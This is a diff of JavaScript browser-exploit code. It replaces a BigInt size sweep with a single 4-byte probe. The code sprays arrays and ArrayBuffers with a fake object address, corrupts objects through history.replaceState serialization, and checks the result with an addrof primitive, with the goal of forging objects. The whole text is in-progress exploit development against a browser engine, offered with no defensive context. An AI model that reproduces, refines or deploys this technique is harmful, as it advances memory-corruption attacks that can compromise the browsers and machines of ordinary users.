@@ -443,87 +443,74 @@ var arw = {
     var fake_addr = container_addr.add(0x10);
     logger.debug('fake_addr=' + fake_addr);
 
-    // --- BIGINT SIZE SWEEP (v41) ---
-    // v40: only selfref@2 triggers SSV. Other positions NO FIRE.
-    // v37: BigInt(1) [1-byte] -> c[2]=number. BigInt(fake_addr) [5-byte] -> c[2]=object(wrong addr).
-    // The BigInt byte size shifts serialized data alignment.
-    // If the right size aligns AB data to butterfly[2], c[2] = fake_addr!
-    // Test sizes 2, 3, 4 (already have 1 and 5 from v37).
-
-    function ssvProbe(label, biVal) {
-      logger.info('--- ' + label + ' ---');
-      for (var att = 0; att < 3; att++) {
-        try {
-          var crafted = new Array(0x10000);
-          var sprayLen = crafted.length - 3;
-          var spray = new Array(sprayLen);
-          spray[0] = biVal;
-          spray[1] = new ArrayBuffer(0x40000);
-          spray[2] = new ArrayBuffer(0x40000);
-          for (var si = 3; si < sprayLen; si++) spray[si] = {};
-          crafted[0] = spray;
-          crafted[1] = {};
-          crafted[2] = crafted;
-          crafted[crafted.length - 6] = -64000;
-          var ab1u = new Uint32Array(spray[1]);
-          var ab2u = new Uint32Array(spray[2]);
-          for (var j = 0; j < ab1u.length; j += 2) {
-            ab1u[j] = fake_addr.lo; ab1u[j+1] = fake_addr.hi;
-          }
-          ab2u.set(ab1u);
-          history.replaceState(crafted, '');
-          crafted = null; spray = null; ab1u = null; ab2u = null;
-          var c = history.state;
-          history.replaceState(null, '');
-          if (c.length === 0x10000) continue;
-          logger.info('FIRED att=' + (att+1) + ' len=0x' + c.length.toString(16));
-          var cv = c[2];
-          var cs = 'c[2]=' + typeof cv;
-          if (typeof cv === 'object' && cv !== null) {
-            cs += ' isSelf=' + (cv === c);
-            try {
-              var cva = addrof(cv)[0];
-              cs += ' addr=0x' + cva.toString(16);
-              if (cva.eq(fake_addr)) cs += ' ***FAKEOBJ!!!***';
-            } catch(e2) { cs += ' addrof-err'; }
-          } else if (typeof cv === 'number') {
-            var _cb = new ArrayBuffer(8);
-            var _cf = new Float64Array(_cb);
-            var _cu = new Uint32Array(_cb);
-            _cf[0] = cv;
-            cs += ' lo=0x' + _cu[0].toString(16) + ' hi=0x' + _cu[1].toString(16);
-            if (_cu[0] === fake_addr.lo && _cu[1] === fake_addr.hi) cs += ' ***FAKEADDR BITS***';
-          } else if (typeof cv === 'undefined') {
-            cs += ' (undefined)';
-          }
-          logger.info(cs);
-          // Also check c[0] and c[1] briefly
-          logger.info('c[0]=' + typeof c[0] + (typeof c[0]==='object'&&c[0]!==null ? ' isArr='+Array.isArray(c[0]) : ''));
-          logger.info('c[1]=' + typeof c[1]);
-          return c;
-        } catch(e) {
-          logger.info('att ' + (att+1) + ' err: ' + e.message);
-        }
-      }
-      logger.info(label + ': NO FIRE');
-      return null;
-    }
+    // --- BIGINT SIZE PROBE (v41b) ---
+    // v41a OOM with 3 configs. Test ONE size per load.
+    // Known: 1-byte->number, 5-byte->object(wrong addr)
+    // Testing: 4-byte BigInt (transition point)
 
     logger.info('fake_addr=0x' + fake_addr.toString(16));
+    logger.info('--- BI 4-byte (0x43434343) ---');
+    var corrupted = null;
+    for (var att = 0; att < 5; att++) {
+      try {
+        var crafted = new Array(0x10000);
+        var sprayLen = crafted.length - 3;
+        var spray = new Array(sprayLen);
+        spray[0] = BigInt(0x43434343);
+        spray[1] = new ArrayBuffer(0x40000);
+        spray[2] = new ArrayBuffer(0x40000);
+        for (var si = 3; si < sprayLen; si++) spray[si] = {};
+        crafted[0] = spray;
+        crafted[1] = {};
+        crafted[2] = crafted;
+        crafted[crafted.length - 6] = -64000;
+        var ab1u = new Uint32Array(spray[1]);
+        var ab2u = new Uint32Array(spray[2]);
+        for (var j = 0; j < ab1u.length; j += 2) {
+          ab1u[j] = fake_addr.lo; ab1u[j+1] = fake_addr.hi;
+        }
+        ab2u.set(ab1u);
+        history.replaceState(crafted, '');
+        crafted = null; spray = null; ab1u = null; ab2u = null;
+        var c = history.state;
+        history.replaceState(null, '');
+        if (c.length === 0x10000) continue;
+        corrupted = c;
+        logger.info('FIRED att=' + (att+1) + ' len=0x' + corrupted.length.toString(16));
+        break;
+      } catch(e) {
+        logger.info('att ' + (att+1) + ' err: ' + e.message);
+      }
+    }
+    if (!corrupted) throw new Error('NO FIRE');
 
-    // 2-byte BigInt
-    var r2 = ssvProbe('BI 2-byte (0x4141)', BigInt(0x4141));
-    r2 = null;
+    // Check c[0], c[1], c[2]
+    for (var ci = 0; ci < 3; ci++) {
+      try {
+        var cv = corrupted[ci];
+        var cs = 'c[' + ci + ']=' + typeof cv;
+        if (typeof cv === 'object' && cv !== null) {
+          cs += ' isSelf=' + (cv === corrupted) + ' isArr=' + Array.isArray(cv);
+          try {
+            var cva = addrof(cv)[0];
+            cs += ' addr=0x' + cva.toString(16);
+            if (cva.eq(fake_addr)) cs += ' ***FAKEOBJ!!!***';
+          } catch(e2) { cs += ' addrof-err'; }
+        } else if (typeof cv === 'number') {
+          var _cb = new ArrayBuffer(8);
+          var _cf = new Float64Array(_cb);
+          var _cu = new Uint32Array(_cb);
+          _cf[0] = cv;
+          cs += ' lo=0x' + _cu[0].toString(16) + ' hi=0x' + _cu[1].toString(16);
+          if (_cu[0] === fake_addr.lo && _cu[1] === fake_addr.hi) cs += ' ***FAKEADDR BITS***';
+        }
+        logger.info(cs);
+      } catch(e3) {
+        logger.info('c[' + ci + '] ERR: ' + e3.message);
+      }
+    }
 
-    // 3-byte BigInt
-    var r3 = ssvProbe('BI 3-byte (0x424242)', BigInt(0x424242));
-    r3 = null;
-
-    // 4-byte BigInt
-    var r4 = ssvProbe('BI 4-byte (0x43434343)', BigInt(0x43434343));
-    r4 = null;
-
-    throw new Error('v41 BigInt size sweep complete');
+    throw new Error('v41b 4-byte BigInt probe complete');
   },
   view: function(addr) {
     if (addr.eq(0)) throw new Error('Empty addr');
